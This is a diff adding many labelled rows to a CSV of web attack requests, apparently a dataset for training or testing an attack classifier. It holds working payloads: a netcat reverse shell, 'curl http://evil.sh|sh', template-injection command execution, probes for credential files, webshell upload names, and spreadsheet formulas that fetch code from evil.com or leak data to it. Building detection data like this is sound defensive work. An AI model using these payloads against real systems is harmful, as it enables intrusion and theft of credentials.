+/api/v1/deploy?tag=v1.0;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 1.2.3.4 9001 >/tmp/f,rce,1.0
+/api/v1/healthcheck?host=127.0.0.1${IFS}&&${IFS}cat${IFS}/etc/passwd,rce,1.0
+"/api/v1/healthcheck?host=127.0.0.1;{echo,Y2F0IC9ldGMvcGFzc3dk}|{base64,-d}|{bash,-i}",rce,1.0
+/api/v1/cron?expr=* * * * * curl http://evil.sh|sh,rce,1.0
+/api/v1/worker?task=ping;net user hacker Pass123! /add,rce,1.0
 {{7*7}},ssti_basic,0.7
 ${7*7},ssti_basic,0.7
 /search?q={{7*7}},ssti_basic,0.7
 <%= 7*7 %>,ssti_basic,0.7
 #{7*7},ssti_basic,0.7
 /preview?name={{7*'7'}},ssti_basic,0.7
+/render?text={{7*7}},ssti_basic,0.7
+/render?text=${7*7},ssti_basic,0.7
+/render?text=#{7*7},ssti_basic,0.7
+/render?text=<%= 7*7 %>,ssti_basic,0.7
+/render?text=@(7*7),ssti_basic,0.7
+/render?text=*{7*7},ssti_basic,0.7
+/greet?name={{1337+1337}},ssti_basic,0.7
+/greet?name=${1337+1337},ssti_basic,0.7
+/greet?name=#{1337+1337},ssti_basic,0.7
+/greet?name=<%= 1337+1337 %>,ssti_basic,0.7
+/greet?name={{'a'+'b'}},ssti_basic,0.7
+/greet?name={{7*'7'}},ssti_basic,0.7
+/greet?name=${'a'.concat('b')},ssti_basic,0.7
+/greet?name={{dump(app)}},ssti_basic,0.7
+/greet?name={{_self}},ssti_basic,0.7
+/greet?name={{request}},ssti_basic,0.7
+/greet?name={{settings}},ssti_basic,0.7
+/greet?name=${applicationScope},ssti_basic,0.7
+/greet?name=${sessionScope},ssti_basic,0.7
+/greet?name=#{session},ssti_basic,0.7
+/greet?name=<%= Environment.Version %>,ssti_basic,0.7
+/email/preview?subject={{9*9}},ssti_basic,0.7
+/email/preview?body=${9*9},ssti_basic,0.7
+/invoice/preview?title={{3*333}},ssti_basic,0.7
+/profile/card?bio={{user.class}},ssti_basic,0.7
+/profile/card?bio=${user.getClass()},ssti_basic,0.7
+/profile/card?bio=#{user.class},ssti_basic,0.7
+/search?q=%7B%7B7*7%7D%7D,ssti_basic,0.7
+/search?q=%24%7B7*7%7D,ssti_basic,0.7
+/search?q=%23%7B7*7%7D,ssti_basic,0.7
+/search?q=%3C%25%3D7*7%25%3E,ssti_basic,0.7
+/template/test?v={{12*12}},ssti_basic,0.7
+/template/test?v=${12*12},ssti_basic,0.7
+/template/test?v={{true}},ssti_basic,0.7
+/template/test?v={{range(5)}},ssti_basic,0.7
+/template/test?v={{lipsum}},ssti_basic,0.7
+/template/test?v={{cycler}},ssti_basic,0.7
+/template/test?v={{joiner}},ssti_basic,0.7
+/template/test?v={{namespace}},ssti_basic,0.7
+/template/test?v=${.version},ssti_basic,0.7
+/template/test?v=${.now},ssti_basic,0.7
+/template/test?v=<#-- test -->${7*7},ssti_basic,0.7
+/template/test?v=#set($x=7*7)$x,ssti_basic,0.7
+/template/test?v={{= 7*7 }},ssti_basic,0.7
+/template/test?v={{8*8}},ssti_basic,0.7
+/template/test?v={smart.version},ssti_basic,0.7
+/template/test?v={{ 'test' | upper }},ssti_basic,0.7
+/template/test?v=${'test'.toUpperCase()},ssti_basic,0.7
+/template/test?v=#{ 'test'.upcase },ssti_basic,0.7
 {{config}},ssti_advanced,0.95
 {{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}},ssti_advanced,0.95
 ${T(java.lang.Runtime).getRuntime().exec('id')},ssti_advanced,0.95
 /render?template={{''.__class__.__mro__[1].__subclasses__()}},ssti_advanced,0.95
 {{self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read()}},ssti_advanced,0.95
 "<#assign ex=""freemarker.template.utility.Execute""?new()>${ex(""id"")}",ssti_advanced,0.95
+/render?template={{config.items()}},ssti_advanced,0.95
+/render?template={{config['SECRET_KEY']}},ssti_advanced,0.95
+/render?template={{cycler.__init__.__globals__.os.popen('whoami').read()}},ssti_advanced,0.95
+/render?template={{joiner.__init__.__globals__.os.popen('cat /etc/passwd').read()}},ssti_advanced,0.95
+/render?template={{namespace.__init__.__globals__.os.popen('id').read()}},ssti_advanced,0.95
+/render?template={{lipsum.__globals__['os'].popen('id').read()}},ssti_advanced,0.95
+/render?template={{url_for.__globals__['os'].popen('uname -a').read()}},ssti_advanced,0.95
+/render?template={{get_flashed_messages.__globals__['os'].popen('id').read()}},ssti_advanced,0.95
+/render?template={{request['application']['__globals__']['__builtins__']['__import__']('os').popen('id').read()}},ssti_advanced,0.95
+/render?template={{''.__class__.__base__.__subclasses__()[104].__init__.__globals__['sys'].modules['os'].popen('id').read()}},ssti_advanced,0.95
+"/render?template={{_self.env.registerUndefinedFilterCallback(""exec"")}}{{_self.env.getFilter(""id"")}}",ssti_advanced,0.95
+"/render?template={{_self.env.registerUndefinedFilterCallback(""system"")}}{{_self.env.getFilter(""whoami"")}}",ssti_advanced,0.95
+/render?template={{['id']|filter('system')}},ssti_advanced,0.95
+/render?template={{['cat /etc/passwd']|map('passthru')}},ssti_advanced,0.95
+/render?template=${T(java.lang.Runtime).getRuntime().exec('whoami')},ssti_advanced,0.95
+/render?template=${T(org.apache.commons.io.IOUtils).toString(T(java.lang.Runtime).getRuntime().exec('id').getInputStream())},ssti_advanced,0.95
+/render?template=*{T(java.lang.Runtime).getRuntime().exec('cat /etc/passwd')},ssti_advanced,0.95
+"/render?template=${new java.lang.ProcessBuilder({'/bin/sh','-c','id'}).start()}",ssti_advanced,0.95
+"/render?template=<#assign ob=""freemarker.template.utility.ObjectConstructor""?new()>${ob(""java.lang.ProcessBuilder"",[""/bin/sh"",""-c"",""id""]).start()}",ssti_advanced,0.95
+"/render?template=<#assign jc=""freemarker.template.utility.JythonRuntime""?new()><@jc>import os;os.system(""id"")</@jc>",ssti_advanced,0.95
+/render?template=#set($rt=$Class.forName('java.lang.Runtime'))#set($chr=$Class.forName('java.lang.Character'))#set($str=$Class.forName('java.lang.String'))$rt.getRuntime().exec('id'),ssti_advanced,0.95
+"/render?template=#set($e=""e"")$e.getClass().forName(""java.lang.Runtime"").getMethod(""getRuntime"",null).invoke(null,null).exec(""whoami"")",ssti_advanced,0.95
+/render?template=<%= system('id') %>,ssti_advanced,0.95
+/render?template=<%= `cat /etc/passwd` %>,ssti_advanced,0.95
+/render?template=<%= IO.popen('whoami').readlines() %>,ssti_advanced,0.95
+/render?template=<%= File.read('/etc/passwd') %>,ssti_advanced,0.95
+/render?template=#{`id`},ssti_advanced,0.95
+/render?template=#{system('whoami')},ssti_advanced,0.95
+"/render?template={{range.constructor(""return global.process.mainModule.require('child_process').execSync('id')"")()}}",ssti_advanced,0.95
+/render?template={{constructor.constructor('return process.env')()}},ssti_advanced,0.95
+/render?template=${global.process.mainModule.require('child_process').execSync('whoami').toString()},ssti_advanced,0.95
+/render?template=#{root.process.mainModule.require('child_process').execSync('id')},ssti_advanced,0.95
+/render?template={{__import__('os').popen('id').read()}},ssti_advanced,0.95
+/render?template={{settings.SECRET_KEY}},ssti_advanced,0.95
+/render?template={{request.environ}},ssti_advanced,0.95
+/render?template={{''.class.mro()[1].subclasses()}},ssti_advanced,0.95
+/preview?tpl=%7B%7Bconfig.items()%7D%7D,ssti_advanced,0.95
+/preview?tpl=%7B%7Bcycler.__init__.__globals__.os.popen('id').read()%7D%7D,ssti_advanced,0.95
+/preview?tpl=%24%7BT(java.lang.Runtime).getRuntime().exec('id')%7D,ssti_advanced,0.95
+/email/render?body={{self.__dict__._TemplateReference__context.lipsum.__globals__.os.popen('id').read()}},ssti_advanced,0.95
+/email/render?body={{[].__class__.__base__.__subclasses__()}},ssti_advanced,0.95
+/invoice/tpl?code={{request.cookies}},ssti_advanced,0.95
+/invoice/tpl?code={{app.config}},ssti_advanced,0.95
+/invoice/tpl?code=${''.getClass().forName('java.lang.Runtime').getMethods()[6].invoke(''.getClass().forName('java.lang.Runtime')).exec('id')},ssti_advanced,0.95
 /.aws/credentials,security_misconfig,0.6
 /.env,security_misconfig,0.6
 /.env.production,security_misconfig,0.6
@@ -162,6 +1005,86 @@ ${T(java.lang.Runtime).getRuntime().exec('id')},ssti_advanced,0.95
 /graphql?query={users{password}},security_misconfig,0.6
 /swagger-ui.html,security_misconfig,0.6
 /phpinfo.php,security_misconfig,0.6
+/.env.local,security_misconfig,0.6
+/.env.staging,security_misconfig,0.6
+/.env.dev,security_misconfig,0.6
+/.env.backup,security_misconfig,0.6
+/.env.old,security_misconfig,0.6
+/.env.save,security_misconfig,0.6
+/.aws/config,security_misconfig,0.6
+/.ssh/id_rsa,security_misconfig,0.6
+/.ssh/authorized_keys,security_misconfig,0.6
+/.docker/config.json,security_misconfig,0.6
+/.kube/config,security_misconfig,0.6
+/.npmrc,security_misconfig,0.6
+/.pypirc,security_misconfig,0.6
+/.htpasswd,security_misconfig,0.6
+/.htaccess,security_misconfig,0.6
+/.DS_Store,security_misconfig,0.6
+/.git/logs/HEAD,security_misconfig,0.6
+/.git/index,security_misconfig,0.6
+/.gitignore,security_misconfig,0.6
+/.svn/wc.db,security_misconfig,0.6
+/.hg/hgrc,security_misconfig,0.6
+/wp-config.php.bak,security_misconfig,0.6
+/wp-config.php~,security_misconfig,0.6
+/wp-config.php.save,security_misconfig,0.6
+/wp-config.old,security_misconfig,0.6
+/configuration.php.bak,security_misconfig,0.6
+/settings.py.bak,security_misconfig,0.6
+/database.yml,security_misconfig,0.6
+/config/database.yml,security_misconfig,0.6
+/config/secrets.yml,security_misconfig,0.6
+/docker-compose.yml,security_misconfig,0.6
+/docker-compose.prod.yml,security_misconfig,0.6
+/Dockerfile,security_misconfig,0.6
+/application.yml,security_misconfig,0.6
+/application.properties,security_misconfig,0.6
+/appsettings.json,security_misconfig,0.6
+/appsettings.Production.json,security_misconfig,0.6
+/web.config,security_misconfig,0.6
+/web.config.bak,security_misconfig,0.6
+/dump.sql,security_misconfig,0.6
+/db.sql,security_misconfig,0.6
+/database.sql,security_misconfig,0.6
+/backup.tar.gz,security_misconfig,0.6
+/backup.zip,security_misconfig,0.6
+/site.tar.gz,security_misconfig,0.6
+/www.zip,security_misconfig,0.6
+/actuator,security_misconfig,0.6
+/actuator/beans,security_misconfig,0.6
+/actuator/mappings,security_misconfig,0.6
+/actuator/configprops,security_misconfig,0.6
+/actuator/threaddump,security_misconfig,0.6
+/actuator/loggers,security_misconfig,0.6
+/actuator/scheduledtasks,security_misconfig,0.6
+/actuator/httptrace,security_misconfig,0.6
+/actuator/info,security_misconfig,0.6
+/env,security_misconfig,0.6
+/heapdump,security_misconfig,0.6
+/trace,security_misconfig,0.6
+/server-status,security_misconfig,0.6
+/server-info,security_misconfig,0.6
+/nginx_status,security_misconfig,0.6
+/stub_status,security_misconfig,0.6
+/info.php,security_misconfig,0.6
+/test.php,security_misconfig,0.6
+/debug,security_misconfig,0.6
+/debug/pprof/,security_misconfig,0.6
+/debug/vars,security_misconfig,0.6
+/swagger-ui/index.html,security_misconfig,0.6
+/v2/api-docs,security_misconfig,0.6
+/v3/api-docs,security_misconfig,0.6
+/api-docs,security_misconfig,0.6
+/openapi.json,security_misconfig,0.6
+"/graphql?query={__schema{queryType{name}mutationType{name}types{name,fields{name}}}}",security_misconfig,0.6
+"/graphql?query={__type(name:""User""){fields{name,type{name}}}}",security_misconfig,0.6
+/elmah.axd,security_misconfig,0.6
+/trace.axd,security_misconfig,0.6
+/_profiler/phpinfo,security_misconfig,0.6
+/_debugbar/open,security_misconfig,0.6
+/telescope/requests,security_misconfig,0.6
+/horizon/dashboard,security_misconfig,0.6
 /xmlrpc.php,scanner,0.45
 /manager/html,scanner,0.45
 /jmx-console,scanner,0.45
@@ -170,6 +1093,64 @@ ${T(java.lang.Runtime).getRuntime().exec('id')},ssti_advanced,0.95
 /wp-login.php,scanner,0.45
 /web-console/ServerInfo.jsp,scanner,0.45
 /cgi-bin/luci,scanner,0.45
+/phpMyAdmin/index.php,scanner,0.45
+/pma/index.php,scanner,0.45
+/myadmin/index.php,scanner,0.45
+/mysql/index.php,scanner,0.45
+/dbadmin/index.php,scanner,0.45
+/adminer.php,scanner,0.45
+/adminer-4.8.1.php,scanner,0.45
+/wp-admin/install.php,scanner,0.45
+/wp-admin/setup-config.php,scanner,0.45
+/wp-content/plugins/revslider/temp/update_extract/revslider/db.php,scanner,0.45
+/wp-json/wp/v2/users,scanner,0.45
+/wordpress/wp-login.php,scanner,0.45
+/blog/wp-login.php,scanner,0.45
+/joomla/administrator/index.php,scanner,0.45
+/administrator/index.php,scanner,0.45
+/drupal/user/login,scanner,0.45
+/user/login?destination=admin,scanner,0.45
+/magento/admin,scanner,0.45
+/downloader/index.php,scanner,0.45
+/manager/status,scanner,0.45
+/host-manager/html,scanner,0.45
+/invoker/JMXInvokerServlet,scanner,0.45
+/invoker/EJBInvokerServlet,scanner,0.45
+/admin-console/login.seam,scanner,0.45
+/console/login/LoginForm.jsp,scanner,0.45
+/wls-wsat/CoordinatorPortType,scanner,0.45
+/_async/AsyncResponseService,scanner,0.45
+/jenkins/script,scanner,0.45
+/jenkins/login,scanner,0.45
+/hudson/script,scanner,0.45
+/solr/admin/info/system,scanner,0.45
+/solr/admin/cores,scanner,0.45
+/owa/auth/logon.aspx,scanner,0.45
+/ecp/Current/exporttool/microsoft.exchange.ediscovery.exporttool.application,scanner,0.45
+/autodiscover/autodiscover.xml,scanner,0.45
+/aspnet_client/system_web/4_0_30319/,scanner,0.45
+/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php,scanner,0.45
+/boaform/admin/formLogin,scanner,0.45
+/HNAP1/,scanner,0.45
+/nmaplowercheck1733000000,scanner,0.45
+/sdk/../../../../../../../etc/vmware/hostd/vmInventory.xml,scanner,0.45
+/dana-na/auth/url_default/welcome.cgi,scanner,0.45
+/remote/login,scanner,0.45
+/sslvpn/portal.html,scanner,0.45
+/global-protect/login.esp,scanner,0.45
+/forticlient/sslvpn_portal,scanner,0.45
+/cfide/administrator/index.cfm,scanner,0.45
+/CFIDE/administrator/enter.cfm,scanner,0.45
+/axis2/axis2-admin/login,scanner,0.45
+/struts2-showcase/index.action,scanner,0.45
+/Telerik.Web.UI.WebResource.axd?type=rau,scanner,0.45
+/ReportServer/Pages/ReportViewer.aspx,scanner,0.45
+/cacti/index.php,scanner,0.45
+/zabbix/index.php,scanner,0.45
+/nagios/cgi-bin/status.cgi,scanner,0.45
+/kibana/app/kibana,scanner,0.45
+/app/kibana,scanner,0.45
+/_plugin/head/,scanner,0.45
 /login?user=admin&pass=1234,credential_stuffing,0.75
 /login?username=admin&password=admin,credential_stuffing,0.75
 /login?username=root&password=root,credential_stuffing,0.75
@@ -178,6 +1159,53 @@ ${T(java.lang.Runtime).getRuntime().exec('id')},ssti_advanced,0.95
 /api/auth/login?email=admin@corp.com&password=Password123,credential_stuffing,0.75
 /signin?user=administrator&pass=qwerty,credential_stuffing,0.75
 /oauth/token?grant_type=password&username=admin&password=123456,credential_stuffing,0.75
+/login?username=admin&password=password,credential_stuffing,0.75
+/login?username=admin&password=12345678,credential_stuffing,0.75
+/login?username=admin&password=admin123,credential_stuffing,0.75
+/login?username=admin&password=P@ssw0rd,credential_stuffing,0.75
+/login?username=admin&password=Welcome1,credential_stuffing,0.75
+/login?username=admin&password=Changeme123,credential_stuffing,0.75
+/login?username=root&password=toor,credential_stuffing,0.75
+/login?username=guest&password=guest,credential_stuffing,0.75
+/login?username=user&password=user123,credential_stuffing,0.75
+/login?username=support&password=support2026,credential_stuffing,0.75
+/login?username=operator&password=operator,credential_stuffing,0.75
+/login?username=sa&password=sa,credential_stuffing,0.75
+/login?email=root@localhost&password=123456,credential_stuffing,0.75
+/login?email=info@company.com&password=Summer2026!,credential_stuffing,0.75
+/login?email=sales@company.com&password=Qwerty123!,credential_stuffing,0.75
+/login?email=hr@company.com&password=Password1!,credential_stuffing,0.75
+/login?email=it@company.com&password=Admin2026!,credential_stuffing,0.75
+/auth/login?username=sysadmin&password=Password01,credential_stuffing,0.75
+/auth/login?username=devops&password=Devops123,credential_stuffing,0.75
+/auth/login?username=jenkins&password=jenkins,credential_stuffing,0.75
+/auth/login?username=tomcat&password=tomcat,credential_stuffing,0.75
+/auth/login?username=manager&password=manager,credential_stuffing,0.75
+/api/v1/auth/login?user=admin&pwd=123456,credential_stuffing,0.75
+/api/v1/auth/login?user=admin&pwd=password1,credential_stuffing,0.75
+/api/v1/auth/token?username=admin&password=admin1234,credential_stuffing,0.75
+/api/v1/sessions?email=admin@domain.com&password=123456789,credential_stuffing,0.75
+/api/v2/login?login=administrator&pass=12345,credential_stuffing,0.75
+/oauth/token?grant_type=password&username=root&password=Password123,credential_stuffing,0.75
+/oauth/token?grant_type=password&username=service&password=Service123,credential_stuffing,0.75
+/oauth2/token?grant_type=password&username=testuser&password=testuser,credential_stuffing,0.75
+/wp-login.php?log=admin&pwd=admin,credential_stuffing,0.75
+/wp-login.php?log=admin&pwd=password123,credential_stuffing,0.75
+/admin/login?username=admin&password=111111,credential_stuffing,0.75
+/admin/login?username=superadmin&password=superadmin,credential_stuffing,0.75
+/portal/signin?user=admin&password=Letmein123,credential_stuffing,0.75
+/sso/login?username=jdoe&password=Spring2026!,credential_stuffing,0.75
+/sso/login?username=asmith&password=Winter2026!,credential_stuffing,0.75
+/vlib/logon.aspx?username=admin&password=password,credential_stuffing,0.75
+/owa/auth.owa?username=administrator&password=Password1,credential_stuffing,0.75
+/api/login?username=admin&pin=0000,credential_stuffing,0.75
+/api/login?username=admin&pin=1234,credential_stuffing,0.75
+/api/login?username=admin&otp=000000,credential_stuffing,0.75
+/api/verify-otp?code=111111&attempt=15,credential_stuffing,0.75
+/api/verify-otp?code=123456&attempt=16,credential_stuffing,0.75
+/api/forgot-password?email=admin@corp.com&enum=1,credential_stuffing,0.75
+/api/check-username?username=administrator,credential_stuffing,0.75
+/api/check-username?username=root,credential_stuffing,0.75
 /api/upload,unrestricted_upload,0.9
 /api/upload?file=shell.php,unrestricted_upload,0.9
 /download?file=invoice.pdf.exe,unrestricted_upload,0.9
@@ -186,6 +1214,53 @@ ${T(java.lang.Runtime).getRuntime().exec('id')},ssti_advanced,0.95
 /api/files/upload?name=webshell.aspx,unrestricted_upload,0.9
 /media/upload?file=payload.phtml,unrestricted_upload,0.9
 /attachments?file=dropper.scr,unrestricted_upload,0.9
+/api/upload?file=cmd.php,unrestricted_upload,0.9
+/api/upload?file=c99.php,unrestricted_upload,0.9
+/api/upload?file=r57.php,unrestricted_upload,0.9
+/api/upload?file=wso.php,unrestricted_upload,0.9
+/api/upload?file=b374k.php,unrestricted_upload,0.9
+/api/upload?file=shell.php5,unrestricted_upload,0.9
+/api/upload?file=shell.php7,unrestricted_upload,0.9
+/api/upload?file=shell.phar,unrestricted_upload,0.9
+/api/upload?file=shell.inc,unrestricted_upload,0.9
+/api/upload?file=shell.jsp,unrestricted_upload,0.9
+/api/upload?file=shell.jspx,unrestricted_upload,0.9
+/api/upload?file=shell.war,unrestricted_upload,0.9
+/api/upload?file=shell.asp,unrestricted_upload,0.9
+/api/upload?file=shell.aspx,unrestricted_upload,0.9
+/api/upload?file=shell.ashx,unrestricted_upload,0.9
+/api/upload?file=shell.asmx,unrestricted_upload,0.9
+/api/upload?file=shell.cer,unrestricted_upload,0.9
+/api/upload?file=shell.cgi,unrestricted_upload,0.9
+/api/upload?file=shell.pl,unrestricted_upload,0.9
+/api/upload?file=shell.py,unrestricted_upload,0.9
+/api/upload?file=shell.sh,unrestricted_upload,0.9
+/api/upload?file=revshell.elf,unrestricted_upload,0.9
+/api/upload?file=beacon.exe,unrestricted_upload,0.9
+/api/upload?file=payload.dll,unrestricted_upload,0.9
+/api/upload?file=macro.docm,unrestricted_upload,0.9
+/api/upload?file=exploit.hta,unrestricted_upload,0.9
+/api/upload?file=stager.vbs,unrestricted_upload,0.9
+/api/upload?file=runner.ps1,unrestricted_upload,0.9
+/api/upload?file=loader.bat,unrestricted_upload,0.9
+/upload?filename=avatar.png.php,unrestricted_upload,0.9
+/upload?filename=resume.pdf.php,unrestricted_upload,0.9
+/upload?filename=photo.jpg.jsp,unrestricted_upload,0.9
+/upload?filename=banner.gif.aspx,unrestricted_upload,0.9
+/upload?filename=shell.php.jpg,unrestricted_upload,0.9
+/upload?filename=shell.php%20,unrestricted_upload,0.9
+/upload?filename=shell.php.,unrestricted_upload,0.9
+/upload?filename=shell.php::$DATA,unrestricted_upload,0.9
+/upload?filename=.htaccess,unrestricted_upload,0.9
+/upload?filename=.user.ini,unrestricted_upload,0.9
+/upload?filename=web.config,unrestricted_upload,0.9
+/api/v1/avatars/upload?filename=exploit.svg,unrestricted_upload,0.9
+/api/v1/documents/upload?filename=xxe.xml,unrestricted_upload,0.9
+/api/v1/import/upload?filename=evil.jar,unrestricted_upload,0.9
+/wp-admin/async-upload.php?name=backdoor.php,unrestricted_upload,0.9
+/ckfinder/core/connector/php/connector.php?command=FileUpload&type=Files,unrestricted_upload,0.9
+/fckeditor/editor/filemanager/connectors/php/upload.php,unrestricted_upload,0.9
+/elFinder/php/connector.minimal.php?cmd=upload,unrestricted_upload,0.9
 /api/search?q=*,nosql_search_injection,0.75
 /api/search?q=_exists_:password,nosql_search_injection,0.75
 /api/search?q=script:*,nosql_search_injection,0.75
@@ -193,12 +1268,103 @@ ${T(java.lang.Runtime).getRuntime().exec('id')},ssti_advanced,0.95
 /api/login?password[$gt]=,nosql_search_injection,0.75
 /api/items?filter[$where]=sleep(5000),nosql_search_injection,0.75
 /search?q=password:* OR token:*,nosql_search_injection,0.75
+/api/users?username[$ne]=admin&password[$ne]=admin,nosql_search_injection,0.75
+/api/login?username[$regex]=^admin&password[$ne]=1,nosql_search_injection,0.75
+/api/login?username[$in][]=admin&username[$in][]=root&password[$gt]=,nosql_search_injection,0.75
+/api/login?username=admin&password[$regex]=.*,nosql_search_injection,0.75
+/api/login?username=admin&password[$exists]=true,nosql_search_injection,0.75
+/api/login?username[$nin][]=guest&password[$ne]=,nosql_search_injection,0.75
+/api/users?role[$ne]=user,nosql_search_injection,0.75
+/api/users?email[$regex]=@corp\.com$,nosql_search_injection,0.75
+/api/users?token[$exists]=true,nosql_search_injection,0.75
+/api/orders?user_id[$gt]=0,nosql_search_injection,0.75
+/api/orders?total[$gte]=0&status[$ne]=cancelled,nosql_search_injection,0.75
+/api/items?filter[$where]=this.password.length > 0,nosql_search_injection,0.75
+/api/items?filter[$where]=function(){return true;},nosql_search_injection,0.75
+/api/items?$where=1==1,nosql_search_injection,0.75
+/api/items?$where=sleep(3000),nosql_search_injection,0.75
+"/api/v1/accounts?filter={""username"":{""$ne"":null},""password"":{""$ne"":null}}",nosql_search_injection,0.75
+"/api/v1/accounts?query={""$or"":[{""role"":""admin""},{""isAdmin"":true}]}",nosql_search_injection,0.75
+"/api/v1/products?where={""$expr"":{""$gt"":[""$price"",0]}}",nosql_search_injection,0.75
+/api/search?q=_exists_:api_key,nosql_search_injection,0.75
+/api/search?q=_exists_:secret,nosql_search_injection,0.75
+/api/search?q=_exists_:ssn,nosql_search_injection,0.75
+/api/search?q=secret_key:*,nosql_search_injection,0.75
+/api/search?q=email:*@* AND role:admin,nosql_search_injection,0.75
+/api/search?q=*:*,nosql_search_injection,0.75
+/api/search?q=password:/^[a-z0-9]+$/,nosql_search_injection,0.75
+/elasticsearch/_search?q=_exists_:credentials,nosql_search_injection,0.75
+/solr/select?q=*:*&wt=json,nosql_search_injection,0.75
+/solr/select?q={!func}sleep(5000),nosql_search_injection,0.75
+/api/directory?filter=(|(uid=*)(userPassword=*)),nosql_search_injection,0.75
+/api/directory?user=*)(uid=*))(|(uid=*,nosql_search_injection,0.75
+/api/directory?login=admin)(|(password=*),nosql_search_injection,0.75
+/api/directory?cn=*)(objectClass=*,nosql_search_injection,0.75
+/api/xpath?user=' or '1'='1' or ''=',nosql_search_injection,0.75
+/api/xpath?query=//users/user[username/text()='admin']/password/text(),nosql_search_injection,0.75
+"/api/xpath?node=//*[contains(name(),'pass')]",nosql_search_injection,0.75
+/api/v2/find?username%5B%24ne%5D=1&password%5B%24ne%5D=1,nosql_search_injection,0.75
+/api/v2/find?password%5B%24regex%5D=^a,nosql_search_injection,0.75
+/api/v2/find?%24where=this.isAdmin%3D%3Dtrue,nosql_search_injection,0.75
+/api/v2/query?filter[$not][$eq]=null,nosql_search_injection,0.75
+/api/v2/query?filter[$elemMatch][role]=admin,nosql_search_injection,0.75
+/api/v2/query?filter[$size]=0,nosql_search_injection,0.75
+/api/v2/query?filter[$type]=2,nosql_search_injection,0.75
+/api/v2/query?filter[$mod][]=2&filter[$mod][]=0,nosql_search_injection,0.75
+/api/logs/search?q=level:* AND message:*token*,nosql_search_injection,0.75
+/api/logs/search?q=_missing_:deleted_at,nosql_search_injection,0.75
+/api/customers?search=*' OR '1'='1,nosql_search_injection,0.75
+/api/customers?q=credit_card:*,nosql_search_injection,0.75
 /api/export?value==cmd|' /C calc'!A0,csv_formula_injection,0.65
 /api/export?delimiter=;,csv_formula_injection,0.65
 /api/export?value==SUM(1+1),csv_formula_injection,0.65
 /report/download?name=@SUM(1+1)*cmd|' /C calc'!A0,csv_formula_injection,0.65
 /export.csv?header=+cmd|' /C powershell'!A0,csv_formula_injection,0.65
 /api/csv?cell=-2+3+cmd|' /C calc'!A0,csv_formula_injection,0.65
+/api/export?name==cmd|' /C calc'!A1,csv_formula_injection,0.65
+/api/export?name==cmd|' /C notepad'!A1,csv_formula_injection,0.65
+/api/export?name==cmd|' /C whoami > c:\temp\pwn.txt'!A0,csv_formula_injection,0.65
+"/api/export?name==powershell|' -c IEX(New-Object Net.WebClient).DownloadString(""http://evil/p.ps1"")'!A0",csv_formula_injection,0.65
+"/api/export?formula==HYPERLINK(""http://evil.com/leak?data=""&A1,""Click here"")",csv_formula_injection,0.65
+"/api/export?formula==HYPERLINK(""https://attacker.tld/""&B2&C2,""View Report"")",csv_formula_injection,0.65
+"/api/export?formula==WEBSERVICE(""http://evil.com/exfil?d=""&A1)",csv_formula_injection,0.65
+"/api/export?formula==IMPORTXML(""http://evil.com/""&A1,""//a"")",csv_formula_injection,0.65
+"/api/export?formula==IMPORTDATA(""http://evil.com/leak.csv?v=""&A1)",csv_formula_injection,0.65
+"/api/export?formula==IMPORTRANGE(""https://docs.google.com/spreadsheets/d/123"",""A1:Z99"")",csv_formula_injection,0.65
+"/api/export?formula==DDE(""cmd"";""/C calc"";""__DdeLink"")",csv_formula_injection,0.65
+/api/export?formula=@SUM(A1:A10)+cmd|' /C calc'!A0,csv_formula_injection,0.65
+"/api/export?formula=+HYPERLINK(""http://c2.evil.com"",""Update"")",csv_formula_injection,0.65
+/api/export?formula=-1+1+cmd|' /C powershell -enc JABhAD0AMQA='!A0,csv_formula_injection,0.65
+/report/csv?title==1+1,csv_formula_injection,0.65
+/report/csv?title==2*3+cmd|' /C calc'!A0,csv_formula_injection,0.65
+/report/csv?comment=+2+3+cmd|' /C calc'!A0,csv_formula_injection,0.65
+"/report/csv?comment=-2+3+HYPERLINK(""http://evil.com"",""Open"")",csv_formula_injection,0.65
+"/report/csv?comment=@HYPERLINK(""http://evil.com"",""Open"")",csv_formula_injection,0.65
+/users/export.csv?company==cmd|' /C mshta http://evil.com/a.hta'!A0,csv_formula_injection,0.65
+/users/export.csv?note==MSEXCEL|'\..\..\..\Windows\System32\cmd.exe /c calc.exe'!'',csv_formula_injection,0.65
+"/orders/export?customer_name==CMD|' /C rundll32.exe url.dll,OpenURL http://evil.com'!A0",csv_formula_injection,0.65
+/orders/export?address=+cmd|' /C net user hacker Pass123 /add'!A0,csv_formula_injection,0.65
+/orders/export?notes=-cmd|' /C regsvr32 /s /n /u /i:http://evil.com/s.sct scrobj.dll'!A0,csv_formula_injection,0.65
+/leads/export?first_name=@cmd|' /C certutil -urlcache -f http://evil.com/a.exe a.exe'!A0,csv_formula_injection,0.65
+"/leads/export?last_name==INFO(""directory"")",csv_formula_injection,0.65
+"/leads/export?last_name==CELL(""filename"")",csv_formula_injection,0.65
+/analytics/export.csv?label=%3Dcmd%7C%27%20%2FC%20calc%27%21A0,csv_formula_injection,0.65
+/analytics/export.csv?label=%3DHYPERLINK%28%22http%3A%2F%2Fevil.com%22%2C%22x%22%29,csv_formula_injection,0.65
+/analytics/export.csv?label=%40SUM%281%2B1%29*cmd%7C%27%20%2FC%20calc%27%21A0,csv_formula_injection,0.65
+/analytics/export.csv?label=%2Bcmd%7C%27%20%2FC%20calc%27%21A0,csv_formula_injection,0.65
+/analytics/export.csv?label=-cmd%7C%27%20%2FC%20calc%27%21A0,csv_formula_injection,0.65
+/billing/export?memo==1+cmd|' /C bitsadmin /transfer j http://evil.com/b.exe c:\b.exe'!A0,csv_formula_injection,0.65
+"/billing/export?memo==CHAR(61)&""cmd|' /C calc'!A0""",csv_formula_injection,0.65
+"/surveys/export?answer==IF(1=1,HYPERLINK(""http://evil.com/""&A2,""View""),"""")",csv_formula_injection,0.65
+"/surveys/export?answer==CONCATENATE(""=cmd|"",""' /C calc'!A0"")",csv_formula_injection,0.65
+"/contacts/export?org==EXEC(""calc.exe"")",csv_formula_injection,0.65
+"/contacts/export?org==CALL(""Kernel32"",""WinExec"",""JJ"",""calc.exe"",1)",csv_formula_injection,0.65
+"/contacts/export?org==REGISTER(""Kernel32"",""WinExec"",""JJ"",""WinExec"",1)",csv_formula_injection,0.65
+/api/v1/reports/download.csv?col1==cmd|' /C calc'!A0,csv_formula_injection,0.65
+"/api/v1/reports/download.csv?col1=+SUM(1,2)+cmd|' /C calc'!A0",csv_formula_injection,0.65
